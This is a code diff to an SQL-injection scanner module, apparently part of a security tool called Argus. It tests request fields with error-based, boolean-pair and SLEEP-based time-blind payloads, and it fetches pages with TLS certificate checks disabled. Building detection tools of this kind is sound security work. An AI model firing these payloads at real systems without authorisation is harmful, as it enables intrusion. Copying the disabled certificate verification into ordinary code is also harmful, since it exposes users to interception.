@@ -151,76 +151,218 @@ def _fetch(url: str, timeout: int = 20) -> tuple[str, int, float]:
     ctx.verify_mode = ssl.CERT_NONE
     req = urllib.request.Request(url, headers={"User-Agent": "Mozilla/5.0 (Argus)"})
     started = time.monotonic()
-    with urllib.request.urlopen(req, timeout=timeout, context=ctx) as resp:
-        body = resp.read(400_000).decode("utf-8", "replace")
-        return body, resp.status, time.monotonic() - started
-
-
-def _test_candidate(candidate: str) -> list[dict]:
-    split = urllib.parse.urlsplit(candidate)
-    query = urllib.parse.parse_qsl(split.query, keep_blank_values=True)
-    if not query:
-        return []
-    # Stack hint from URL shape only (no fingerprinting request here).
-    stack_hint = "mysql/postgres generic"
-    payloads = _llm_payloads(stack_hint) or list(FALLBACK_PAYLOADS)
-    # Enforce blocklist + cap even on the fallback list.
-    payloads = [(t, p) for (t, p) in payloads if not _BLOCKED.search(p)][:14]
-
     try:
-        base_body, _, _ = _fetch(candidate)
-    except (urllib.error.URLError, OSError) as exc:
-        print(f"sqli_polyglot: baseline unreachable for {candidate}: {exc}",
+        with urllib.request.urlopen(req, timeout=timeout, context=ctx) as resp:
+            body = resp.read(400_000).decode("utf-8", "replace")
+            return body, resp.status, time.monotonic() - started
+    except urllib.error.HTTPError as http_err:
+        # 4xx/5xx is a response with evidence, not a transport failure.
+        try:
+            body = http_err.read(400_000).decode("utf-8", "replace")
+        except Exception:
+            body = ""
+        return body, http_err.code, time.monotonic() - started
+
+
+def _probe(tpl: dict, name: str, raw_value: str):
+    """Send one mutated probe for a single field of a request template.
+    Returns (body, elapsed) or None on transport failure."""
+    try:
+        from tools.scripts.request_surface import send as _send  # type: ignore
+    except Exception:
+        _send = None  # pragma: no cover
+    if _send is None or tpl.get("kind", "get") == "get":
+        split = tpl.get("split") or urllib.parse.urlsplit(tpl["url"])
+        query = list(urllib.parse.parse_qsl(split.query, keep_blank_values=True))
+        idx = next((i for i, (n, _) in enumerate(query) if n == name), None)
+        if idx is None:
+            return None
+        query[idx] = (name, raw_value)
+        probe = urllib.parse.urlunsplit(
+            split._replace(query=urllib.parse.urlencode(query))
+        )
+        try:
+            body, _status, elapsed = _fetch(probe)
+            return body, elapsed
+        except (urllib.error.URLError, OSError):
+            return None
+    try:
+        r = _send(tpl, {name: raw_value})
+    except Exception:
+        return None
+    return (r[0], r[2]) if r is not None else None
+
+
+def _has_sql_error(body: str) -> bool:
+    lowered = body.lower()
+    return any(re.search(sig, lowered) for sig in _SQL_ERROR_SIGNATURES)
+
+
+# Canonical boolean pairs, tried explicitly per parameter so the verdict never
+# depends on LLM payload ordering. Each pair is (true_condition, false_condition).
+_BOOLEAN_PAIRS: list[tuple[str, str]] = [
+    ("{V}' AND '1'='1", "{V}' AND '1'='2"),
+    ('{V}" AND "1"="1', '{V}" AND "1"="2'),
+]
+
+
+def _test_boolean_pair(tpl: dict, name: str, value: str,
+                       base_len: int) -> dict | None:
+    """Order-independent boolean differential: send true AND false explicitly,
+    compare each to the baseline. True must look like baseline, false must differ."""
+    for true_t, false_t in _BOOLEAN_PAIRS:
+        r_true = _probe(tpl, name, true_t.replace("{V}", value))
+        r_false = _probe(tpl, name, false_t.replace("{V}", value))
+        if r_true is None or r_false is None:
+            continue
+        true_len, false_len = len(r_true[0]), len(r_false[0])
+        near = max(50, base_len // 20)
+        far = max(200, base_len // 10)
+        if abs(true_len - base_len) < near and abs(false_len - base_len) > far:
+            return {
+                "param": name, "technique": "SQL_INJECTION_BOOLEAN_BLIND",
+                "title": "Boolean-based blind injection (true/false length differential)",
+                "payload": true_t.replace("{V}", value),
+                "evidence": "CONFIRMED",
+            }
+    return None
+
+
+def _baseline_timing(tpl: dict, name: str, value: str) -> float | None:
+    """Median of 3 baseline samples so one slow response cannot fake a differential."""
+    samples: list[float] = []
+    for _ in range(3):
+        r = _probe(tpl, name, value)
+        if r is None:
+            return None
+        samples.append(r[1])
+    samples.sort()
+    return samples[1]
+
+
+def _test_time_differential(tpl: dict, name: str, value: str,
+                            base_elapsed: float) -> dict | None:
+    """Time differential with baseline AND control: SLEEP(2) must delay ~2s
+    while a same-length benign comment payload must not. Single-sample elapsed
+    checks are rejected — jitter alone used to confirm time-blind SQLi."""
+    if base_elapsed > 1.0:
+        # Baseline already slow/flaky: timing proves nothing here.
+        return None
+    sleep_payloads = ["{V}' AND SLEEP(2)-- -", '{V}" AND SLEEP(2)-- -']
+    control = value + "/**arguscontrol**/"
+    for sleep_t in sleep_payloads:
+        delays: list[float] = []
+        ok = True
+        for _ in range(2):
+            r = _probe(tpl, name, sleep_t.replace("{V}", value))
+            if r is None:
+                ok = False
+                break
+            delays.append(r[1])
+        if not ok:
+            continue
+        r_ctrl = _probe(tpl, name, control)
+        if r_ctrl is None:
+            continue
+        if (all(d >= base_elapsed + 1.5 for d in delays)
+                and r_ctrl[1] < base_elapsed + 1.0):
+            return {
+                "param": name, "technique": "SQL_INJECTION_TIME_BLIND",
+                "title": ("Time-based blind injection (SLEEP(2) delay on 2/2 runs, "
+                            "baseline + control unaffected)"),
+                "payload": sleep_t.replace("{V}", value),
+                "evidence": "CONFIRMED",
+            }
+    return None
+
+
+def _test_template(tpl: dict, payloads: list[tuple[str, str]]) -> list[dict]:
+    """Test every field of one request template (GET/POST/JSON/GraphQL)."""
+    try:
+        from tools.scripts.request_surface import ledger as _ledger  # type: ignore
+    except Exception:  # pragma: no cover - request_surface always ships with the shim
+
+        def _ledger(*_args: object) -> None:
+            """Fallback no-op."""
+    fields = tpl.get("fields") or {}
+    if not fields:
+        return []
+    try:
+        if tpl.get("kind", "get") == "get":
+            base_body, _, _ = _fetch(tpl["url"])
+        else:
+            from tools.scripts.request_surface import send as _send  # type: ignore
+            _r = _send(tpl, {})
+            base_body = _r[0] if _r is not None else None
+        if base_body is None:
+            raise ValueError("baseline unreachable")
+    except Exception as exc:
+        print(f"sqli_polyglot: baseline unreachable for {tpl.get('url')}: {exc}",
               file=sys.stderr)
+        for name in fields:
+            _ledger("sqli_polyglot", tpl.get("url", ""), tpl, name, "sqli",
+                    "INCONCLUSIVE", "baseline unreachable")
         return []
     base_len = len(base_body)
     confirmed: list[dict] = []
 
-    for param_index, (name, value) in enumerate(query):
+    for name, value in fields.items():
         if any(c["param"] == name for c in confirmed):
             continue
-        true_len: int | None = None
+        # Phase 1: error-based differentials from LLM/fallback payloads.
         for tech, template in payloads:
-            injected = list(query)
-            injected[param_index] = (name, template.replace("{V}", value))
-            probe = urllib.parse.urlunsplit(
-                split._replace(query=urllib.parse.urlencode(injected))
-            )
-            try:
-                body, _status, elapsed = _fetch(probe)
-            except (urllib.error.URLError, OSError):
+            if "SLEEP(" in template.upper():
+                continue  # timing handled in phase 3 with baseline + control
+            r = _probe(tpl, name, template.replace("{V}", value))
+            if r is None:
                 continue
-            lowered = body.lower()
-            if any(re.search(sig, lowered) for sig in _SQL_ERROR_SIGNATURES):
+            if _has_sql_error(r[0]):
                 confirmed.append({
                     "param": name, "technique": "SQL_INJECTION_ERROR",
                     "title": f"{tech} injection (error differential)",
                     "payload": template.replace("{V}", value),
+                    "evidence": "CONFIRMED",
                 })
                 break
-            # Boolean differential: true-condition close to baseline, and the
-            # paired false-condition far from baseline. We compare the '1'='1'
-            # vs '1'='2' pair when both have been tried.
-            if "1'='1" in template.replace("{V}", value):
-                true_len = len(body)
-            if "1'='2" in template.replace("{V}", value) and true_len is not None:
-                if abs(true_len - base_len) < max(50, base_len // 20) and abs(
-                    len(body) - base_len
-                ) > max(200, base_len // 10):
-                    confirmed.append({
-                        "param": name, "technique": "SQL_INJECTION_BOOLEAN_BLIND",
-                        "title": "Boolean-based blind injection (length differential)",
-                        "payload": template.replace("{V}", value),
-                    })
-                    break
-            if elapsed >= 1.7 and "SLEEP(2" in template.upper():
-                confirmed.append({
-                    "param": name, "technique": "SQL_INJECTION_TIME_BLIND",
-                    "title": "Time-based blind injection (SLEEP(2) delay observed)",
-                    "payload": template.replace("{V}", value),
-                })
-                break
-    return [{"url": candidate, **c} for c in confirmed]
+        if any(c["param"] == name for c in confirmed):
+            _ledger("sqli_polyglot", tpl.get("url", ""), tpl, name, "sqli",
+                    "HIT", confirmed[-1]["technique"])
+            continue
+        # Phase 2: explicit order-independent boolean pairs.
+        hit = _test_boolean_pair(tpl, name, value, base_len)
+        if hit is not None:
+            confirmed.append(hit)
+            _ledger("sqli_polyglot", tpl.get("url", ""), tpl, name, "sqli",
+                    "HIT", hit["technique"])
+            continue
+        # Phase 3: time differential against baseline + control.
+        base_t = _baseline_timing(tpl, name, value)
+        if base_t is None:
+            _ledger("sqli_polyglot", tpl.get("url", ""), tpl, name, "sqli",
+                    "INCONCLUSIVE", "baseline timing failed")
+            continue
+        hit = _test_time_differential(tpl, name, value, base_t)
+        if hit is not None:
+            confirmed.append(hit)
+            _ledger("sqli_polyglot", tpl.get("url", ""), tpl, name, "sqli",
+                    "HIT", hit["technique"])
+        else:
+            _ledger("sqli_polyglot", tpl.get("url", ""), tpl, name, "sqli",
+                    "CLEAN", "error/boolean/time differentials negative")
+    return [{"url": tpl.get("url"), **c} for c in confirmed]
+
+
+def _test_candidate(candidate: str) -> list[dict]:
+    """Back-compat wrapper: test one GET URL as a single-field template."""
+    stack_hint = "mysql/postgres generic"
+    payloads = _llm_payloads(stack_hint) or list(FALLBACK_PAYLOADS)
+    payloads = [(t, p) for (t, p) in payloads if not _BLOCKED.search(p)][:14]
+    split = urllib.parse.urlsplit(candidate)
+    query = dict(urllib.parse.parse_qsl(split.query, keep_blank_values=True))
+    if not query:
+        return []
+    return _test_template({"kind": "get", "url": candidate, "fields": query},
+                          payloads)
 
 
 def main() -> int:
@@ -232,22 +374,26 @@ def main() -> int:
     target = args.target if args.target.startswith(("http://", "https://")) else "http://" + args.target
     started = time.monotonic()
     try:
-        candidates = discover(target)[:3]
+        from tools.scripts.request_surface import discover_templates  # type: ignore
+        templates = discover_templates(target)
     except Exception as exc:
         print(f"sqli_polyglot: discovery failed for {target}: {exc}")
         return 0
-    if not candidates:
+    if not templates:
         print(
             "sqli_polyglot: target does not seem to be injectable — no parameter "
             f"or form field found on {target}. Clean negative."
         )
         return 0
 
+    stack_hint = "mysql/postgres generic"
+    payloads = _llm_payloads(stack_hint) or list(FALLBACK_PAYLOADS)
+    payloads = [(t, p) for (t, p) in payloads if not _BLOCKED.search(p)][:14]
     all_confirmed: list[dict] = []
-    for candidate in candidates:
+    for tpl in templates:
         if time.monotonic() - started > args.budget:
             break
-        all_confirmed.extend(_test_candidate(candidate))
+        all_confirmed.extend(_test_template(tpl, payloads))
 
     if all_confirmed:
         # sqlmap-compatible block so existing parsers fire without a new parser.
@@ -259,10 +405,10 @@ def main() -> int:
             print(f"Title: {c['title']}")
             print(f"Payload: {c['payload']}")
         print(f"sqli_polyglot: {len(all_confirmed)} LLM-probed injection point(s) "
-              f"confirmed across {len(candidates)} candidate(s).")
+              f"confirmed across {len(templates)} request template(s).")
     else:
         print(
-            f"sqli_polyglot: {len(candidates)} parameterised URL(s) tested with "
+            f"sqli_polyglot: {len(templates)} request template(s) tested with "
             "LLM-generated polyglots + differentials — target does not seem to "
             "be injectable. Clean negative."
         )
